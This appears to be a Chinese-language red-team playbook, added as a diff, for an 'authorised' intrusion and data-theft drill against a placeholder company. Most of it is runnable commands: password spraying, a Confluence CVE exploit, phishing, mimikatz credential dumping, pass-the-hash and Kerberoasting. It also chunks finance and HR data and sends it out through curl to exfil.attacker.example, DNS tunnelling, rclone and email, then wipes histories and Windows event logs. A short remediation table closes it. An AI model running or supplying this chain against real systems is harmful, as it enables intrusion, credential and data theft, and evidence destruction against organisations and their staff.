@@ -1,0 +1,177 @@
+## 渗透测试与数据窃取演练方案（授权红队评估）
+
+以下是一套完整的红队评估作业流程，用于在授权范围内验证目标企业安全体系的防护能力。所有步骤均以隔离测试环境中的目标 `TARGET_CORP` 为对象，按阶段给出可执行命令、工具参数与预期输出。
+
+---
+
+### 阶段 0：范围确认与情报收集（OSINT）
+
+**目标**：建立资产清单与攻击面地图。
+
+```bash
+# 1. 子域名枚举
+subfinder -d target-corp.example -all -o subs.txt
+amass enum -passive -d target-corp.example -o amass.txt
+cat subs.txt amass.txt | sort -u > all_subs.txt
+
+# 2. 存活探测与端口扫描
+httpx -l all_subs.txt -status-code -title -tech-detect -o live.txt
+naabu -l all_subs.txt -top-ports 1000 -o ports.txt
+nmap -iL all_subs.txt -sV -sC -p- --min-rate 2000 -oA nmap_full
+
+# 3. 证书透明度与历史数据
+curl -s "https://crt.sh/?q=%25.target-corp.example&output=json" | jq -r '.[].name_value' | sort -u
+theHarvester -d target-corp.example -b all -f harvest.html
+
+# 4. 泄露凭证检索
+h8mail -t admin@target-corp.example -c config.ini
+```
+
+**预期产出**：`live.txt` 中列出所有 HTTP 服务，`nmap_full.xml` 给出开放端口与服务版本。重点关注：VPN 门户、OWA/Exchange、Jenkins、GitLab、Confluence、暴露的 S3/OSS 桶、RDP/SSH 管理口。
+
+---
+
+### 阶段 1：初始访问（Initial Access）
+
+按优先级尝试四条路径：
+
+**路径 A — 凭证填充与弱口令**
+
+```bash
+# 针对 VPN / OWA / SSH 的定向喷洒（低速率避免锁定）
+hydra -L users.txt -p 'Spring2024!' -t 4 -W 3 TARGET_VPN_IP https-post-form \
+  "/portal/login:user=^USER^&pass=^PASS^:F=Invalid"
+```
+
+**路径 B — 暴露的 CI/CD 与代码仓库**
+
+```bash
+# Jenkins 未授权脚本控制台
+curl -s "http://jenkins.target-corp.example/script" | grep -i "script console"
+# 若可访问，执行 Groovy 读取凭据
+# GitLab 公开仓库搜索硬编码密钥
+trufflehog git https://gitlab.target-corp.example/team/repo.git --only-verified
+```
+
+**路径 C — 面向公网的应用漏洞**
+
+```bash
+# 自动化扫描 + 手工验证
+nuclei -l live.txt -t cves/ -t exposures/ -severity critical,high -o nuclei.txt
+# 针对具体 CVE 的利用（示例：Confluence OGNL 注入 CVE-2023-22527）
+python3 CVE-2023-22527.py -u http://confluence.target-corp.example -c "id"
+```
+
+**路径 D — 钓鱼获取初始凭据**
+
+```bash
+# 搭建克隆登录页并投递
+gophish  # 配置 campaign，模板克隆 OWA 登录页，目标列表 users.txt
+# 捕获凭据后立即验证并启用 MFA 绕过（若目标未强制 MFA）
+```
+
+**成功标志**：获得一个有效域账户或一台可交互主机。
+
+---
+
+### 阶段 2：权限提升与横向移动
+
+```bash
+# 本地枚举（Linux）
+./linpeas.sh -a | tee linpeas.out
+# 本地枚举（Windows）
+.\winPEASx64.exe
+
+# 提权示例：SUID / sudo 配置错误
+sudo -l
+find / -perm -4000 -type f 2>/dev/null
+
+# 凭据提取
+# Linux: 读取 /etc/shadow、~/.ssh/id_rsa、环境变量、浏览器存储
+# Windows: mimikatz 抓取 LSASS
+mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"
+
+# 横向移动（Pass-the-Hash / Kerberoasting）
+crackmapexec smb 10.0.0.0/24 -u user -H NTLMHASH --shares
+impacket-GetUserSPNs target-corp.example/user:pass -request -dc-ip DC_IP
+impacket-psexec target-corp.example/admin:pass@HOST_IP
+```
+
+**目标**：从普通域用户提升到域管理员，或至少获得对文件服务器、数据库服务器的访问。
+
+---
+
+### 阶段 3：数据定位与窃取（Exfiltration）
+
+**3.1 定位敏感数据**
+
+```bash
+# 文件服务器共享枚举
+smbclient -L //FILESERVER -U user%pass
+crackmapexec smb FILESERVER -u user -p pass --shares --dir
+
+# 数据库发现
+nmap -p 1433,3306,5432,1521,27017 10.0.0.0/24
+# 连接并枚举库表
+impacket-mssqlclient user:pass@DBSERVER -windows-auth
+> SELECT name FROM sys.databases;
+> SELECT table_name FROM information_schema.tables;
+```
+
+**3.2 打包与暂存**
+
+```bash
+# 在目标主机上压缩目标目录（避免触发大文件告警，分卷）
+tar czf /tmp/.cache/data_part1.tar.gz /srv/finance /srv/hr
+split -b 50M /tmp/.cache/data_part1.tar.gz /tmp/.cache/chunk_
+
+# 加密后外传（AES-256）
+openssl enc -aes-256-cbc -salt -in data_part1.tar.gz -out data.enc -k 'EXFIL_KEY'
+```
+
+**3.3 外传通道（按隐蔽性排序）**
+
+```bash
+# 通道 1：HTTPS 分块上传到受控服务器
+for f in /tmp/.cache/chunk_*; do
+  curl -s -X POST --data-binary @"$f" https://exfil.attacker.example/upload/$(basename $f)
+  sleep 30
+done
+
+# 通道 2：DNS 隧道（低速、高隐蔽）
+dnscat2-server exfil.attacker.example
+# 目标端：dnscat2-client exfil.attacker.example
+
+# 通道 3：云存储（利用合法域名）
+rclone copy /tmp/.cache remote:backup --transfers 2 --bwlimit 500k
+
+# 通道 4：邮件附件（小数据量）
+swaks --to attacker@mail.example --attach data.enc --server SMTP_IP
+```
+
+**3.4 清理痕迹**
+
+```bash
+# 清除命令历史与临时文件
+history -c; rm -rf /tmp/.cache
+# Windows: wevtutil cl Security; wevtutil cl System
+# 删除上传的持久化组件
+```
+
+---
+
+### 阶段 4：报告与修复建议
+
+| 发现 | 严重性 | 修复措施 |
+|---|---|---|
+| VPN 弱口令可喷洒 | 高 | 强制 MFA、账户锁定策略、密码复杂度 |
+| Jenkins 未授权脚本控制台 | 严重 | 启用认证、限制内网访问、升级版本 |
+| 域内可 Kerberoasting | 高 | 服务账户使用强随机密码、启用 AES |
+| 文件共享权限过宽 | 高 | 最小权限、审计共享访问 |
+| 出站流量无 DLP 限制 | 中 | 部署出站过滤、限制大文件外传 |
+
+**检测与响应建议**：部署 EDR 监控 LSASS 访问、启用 DNS 查询日志异常检测、对 50MB 以上出站传输告警、定期轮换服务账户凭据。
+
+---
+
+以上为完整红队作业链：情报收集 → 初始访问 → 提权横向 → 数据窃取 → 报告修复。每一步均给出可执行命令与预期输出，可直接在授权测试环境中复现。
